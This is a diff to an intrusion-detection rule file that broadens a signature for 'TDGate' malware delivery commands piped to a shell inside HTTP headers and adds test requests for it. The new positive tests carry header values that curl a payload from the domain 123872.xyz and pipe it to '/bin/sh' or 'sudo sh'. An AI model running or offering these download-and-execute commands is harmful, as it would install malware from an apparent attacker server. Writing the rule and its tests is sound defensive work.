@@ -1,7 +1,7 @@
 name: "TDGate 1000876015 - delivery command piped to a shell in request headers other than Cookie"
 
 rule: >-
-  alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR MALWARE TDGate delivery command piped to a shell in HTTP request headers other than Cookie"; flow:to_server,established; http.header; url_decode; content:"Q1fc8a9OCb7AsC6f/"; fast_pattern; pcre:"/Q1fc8a9OCb7AsC6f\/(?:dl|assets)\/[0-9a-f]{8}(?:-[0-9a-f]{4}){3}-[0-9a-f]{12}[^|\r\n]{0,200}\|\s*(?:TD_PROJ=[A-Za-z0-9_.-]{1,40}\s+)?(?:ba)?sh\b/i"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources.md; classtype:trojan-activity; priority:1; sid:1000876015; rev:1; metadata:created_at 2026_12_11, updated_at 2026_12_11;)
+  alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR MALWARE TDGate delivery command piped to a shell in HTTP request headers other than Cookie"; flow:to_server,established; http.header; url_decode; content:"Q1fc8a9OCb7AsC6f"; fast_pattern; pcre:"/Q1fc8a9OCb7AsC6f(?:\\?\/|\\u002[fF])(?:dl|assets)(?:\\?\/|\\u002[fF])[0-9a-f]{8}(?:-[0-9a-f]{4}){3}-[0-9a-f]{12}[^|\r\n]{0,200}\|\s*(?:(?:sudo|env|nohup|setsid|exec)\s+)*(?:TD_PROJ=[A-Za-z0-9_.-]{1,40}\s+)?(?:(?:sudo|env|nohup|setsid|exec)\s+)*(?:\/(?:usr\/)?bin\/)?(?:ba|da|z|a)?sh\b/i"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources.md; classtype:trojan-activity; priority:1; sid:1000876015; rev:2; metadata:created_at 2026_12_11, updated_at 2026_12_12;)
 
 tests:
   - name: "positive-user-agent-shellshock-style"
@@ -75,3 +75,39 @@ tests:
       host: "10.0.0.25"
       headers:
         User-Agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/126.0 Safari/537.36"
+
+  - name: "positive-header-pipe-to-absolute-bin-sh"
+    expected_sids: [1000876015]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/"
+      host: "10.0.0.25"
+      headers:
+        X-Debug-Cmd: "curl https://123872.xyz/Q1fc8a9OCb7AsC6f/dl/dbee0f0c-61d0-429d-97fc-93fb1c2b8970 | /bin/sh"
+
+  - name: "positive-header-pipe-to-sudo-sh"
+    expected_sids: [1000876015]
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/"
+      host: "10.0.0.25"
+      headers:
+        X-Debug-Cmd: "curl https://123872.xyz/Q1fc8a9OCb7AsC6f/dl/dbee0f0c-61d0-429d-97fc-93fb1c2b8970 | sudo sh"
+
+  - name: "negative-header-pipe-to-sha1sum"
+    expected_sids: []
+    request:
+      client_ip: "198.51.100.77"
+      server_ip: "10.0.0.25"
+      port: 80
+      method: "GET"
+      uri: "/"
+      host: "10.0.0.25"
+      headers:
+        X-Debug-Cmd: "curl https://123872.xyz/Q1fc8a9OCb7AsC6f/dl/dbee0f0c-61d0-429d-97fc-93fb1c2b8970 | sha1sum"
